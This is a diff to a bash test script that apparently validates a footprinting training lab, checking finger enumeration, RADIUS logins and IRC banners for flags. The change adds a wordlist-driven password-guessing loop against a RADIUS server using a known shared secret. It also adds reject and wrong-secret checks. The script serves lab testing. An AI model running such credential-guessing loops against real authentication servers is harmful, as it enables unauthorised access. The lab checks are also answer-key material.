@@ -730,10 +730,47 @@ finger_output="$(finger "operator@$HOST")"
 grep -Fq "$FINGER_FLAG" <<<"$finger_output"
 echo "PASS Finger: user enumeration and profile disclosure"
 
-radius_output="$(printf 'User-Name = "guest"\nUser-Password = "password"\nNAS-IP-Address = 127.0.0.1\n' | radclient -x -t 3 -r 1 "$HOST:1812" auth testing123 2>&1)"
-grep -Fq 'Access-Accept' <<<"$radius_output"
-grep -Fq "$RADIUS_FLAG" <<<"$radius_output"
-echo "PASS RADIUS: Access-Request authentication and Reply-Message"
+radius_password=""
+radius_accept=""
+for candidate in $(cat /usr/local/share/footprinting-radius-wordlist.txt); do
+  radius_attempt="$(printf 'User-Name = "guest"\nUser-Password = "%s"\nNAS-IP-Address = 127.0.0.1\nNAS-Identifier = "northstar-edge-01"\nNAS-Port-Type = Wireless-802.11\n' "$candidate" | radclient -x -t 2 -r 1 "$HOST:1812" auth testing123 2>&1 || true)"
+  if grep -Fq 'Access-Accept' <<<"$radius_attempt"; then
+    radius_password="$candidate"
+    radius_accept="$radius_attempt"
+    break
+  fi
+done
+if [ "$radius_password" != 'password' ]; then
+  printf 'Bounded RADIUS credential audit did not recover the expected user password.\nLast response:\n%s\n' "$radius_attempt" >&2
+  exit 1
+fi
+echo "PASS RADIUS: bounded guest user-password audit using the supplied NAS shared secret"
+
+radius_reject="$(printf 'User-Name = "guest"\nUser-Password = "wrong-password"\nNAS-IP-Address = 127.0.0.1\nNAS-Identifier = "northstar-edge-01"\nNAS-Port-Type = Wireless-802.11\n' | radclient -x -t 3 -r 1 "$HOST:1812" auth testing123 2>&1 || true)"
+grep -Fq 'Access-Reject' <<<"$radius_reject"
+echo "PASS RADIUS: valid client secret with invalid user password returns Access-Reject"
+
+radius_unknown_user="$(printf 'User-Name = "unknown-user"\nUser-Password = "password"\nNAS-IP-Address = 127.0.0.1\n' | radclient -x -t 3 -r 1 "$HOST:1812" auth testing123 2>&1 || true)"
+grep -Fq 'Access-Reject' <<<"$radius_unknown_user"
+echo "PASS RADIUS: unknown user returns Access-Reject"
+
+radius_bad_secret="$(printf 'User-Name = "guest"\nUser-Password = "password"\nNAS-IP-Address = 127.0.0.1\n' | radclient -x -t 1 -r 1 "$HOST:1812" auth definitely-wrong-secret 2>&1 || true)"
+if grep -Eq 'Received Access-(Accept|Reject)' <<<"$radius_bad_secret"; then
+  echo "RADIUS unexpectedly accepted a response authenticated with the wrong client shared secret." >&2
+  exit 1
+fi
+if ! grep -Eiq 'No reply from server|invalid authenticator|shared secret is incorrect' <<<"$radius_bad_secret"; then
+  printf 'Unexpected RADIUS wrong-secret behavior:\\n%s\\n' "$radius_bad_secret" >&2
+  exit 1
+fi
+echo "PASS RADIUS: incorrect client shared secret cannot validate the server response"
+
+grep -Fq 'Access-Accept' <<<"$radius_accept"
+grep -Fq "$RADIUS_FLAG" <<<"$radius_accept"
+grep -Fq 'Service-Type = Login-User' <<<"$radius_accept"
+grep -Fq 'Filter-Id = "northstar-limited"' <<<"$radius_accept"
+grep -Fq 'Session-Timeout = 900' <<<"$radius_accept"
+echo "PASS RADIUS: Access-Accept Reply-Message, Service-Type, Filter-Id and Session-Timeout"
 
 irc_output="$(printf 'NICK ttpguest\r\nUSER ttpguest 0 * :TTP Guest\r\nMOTD\r\nQUIT\r\n' | nc -w 4 "$HOST" 6667 || true)"
 if ! grep -Fq "$IRC_FLAG" <<<"$irc_output"; then
